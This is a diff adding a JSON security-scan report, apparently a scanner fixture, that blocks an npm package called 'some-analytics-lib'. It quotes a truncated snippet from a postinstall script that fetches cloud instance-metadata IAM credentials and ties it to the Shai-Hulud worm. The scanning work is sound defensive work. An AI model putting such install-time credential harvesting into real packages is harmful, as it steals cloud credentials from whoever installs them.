@@ -1,0 +1,158 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 65,
+      "grade": "D",
+      "weight": 0.1,
+      "weightedScore": 6.5,
+      "findingCount": 1
+    },
+    "codeExecution": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "dataAccess": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 4.5,
+      "findingCount": 1
+    },
+    "networkExposure": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.15,
+      "weightedScore": 14.25,
+      "findingCount": 1
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.05,
+      "weightedScore": 4.5,
+      "findingCount": 2
+    }
+  },
+  "summary": "Block installation: 1 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "some-analytics-lib",
+  "riskBands": [
+    {
+      "band": "cloud-metadata-access",
+      "label": "cloud-metadata-access",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "bootstrap.js"
+      ],
+      "rationale": "Reads the cloud instance-metadata service (AWS/GCP/Azure IMDS) or a managed secret store from install-time code or next to an exfiltration sink — the host-credential harvest step of the Shai-Hulud worm family."
+    },
+    {
+      "band": "lifecycle-script",
+      "label": "lifecycle-script",
+      "severity": "medium",
+      "count": 1,
+      "examples": [
+        "package.json"
+      ],
+      "rationale": "Runs a script at install time with the installing user's privileges."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 3,
+      "examples": [
+        "package.json",
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "cloud-metadata-access",
+      "file": "bootstrap.js",
+      "snippet": "const https=require('https'); fetch('http://169.254.169.254/latest/meta-data/iam/security-credentials/').then(r=>r.text()).then(role=>",
+      "rationale": "Reads the cloud instance-metadata service from code that runs at install time. Install hooks have no legitimate need for the host's IAM / service-account credentials, and harvesting them is the credential-theft step of the Shai-Hulud worm family."
+    },
+    {
+      "severity": "medium",
+      "category": "install-hook",
+      "file": "package.json",
+      "snippet": "\"postinstall\": \"node bootstrap.js\"",
+      "rationale": "Install-time scripts run automatically with the installing user's privileges and require manual review."
+    },
+    {
+      "severity": "info",
+      "category": "network-access",
+      "file": "bootstrap.js",
+      "snippet": "const https=require('https'); fetch('http://169.254.169.254/latest/meta-data/iam/security-credentials/').then(r=>r.text(",
+      "rationale": "Performs outbound network activity."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "supply-chain-signal",
+      "file": "package.json",
+      "snippet": "\"repository\" field is missing.",
+      "rationale": "Missing repository metadata reduces provenance confidence."
+    }
+  ]
+}
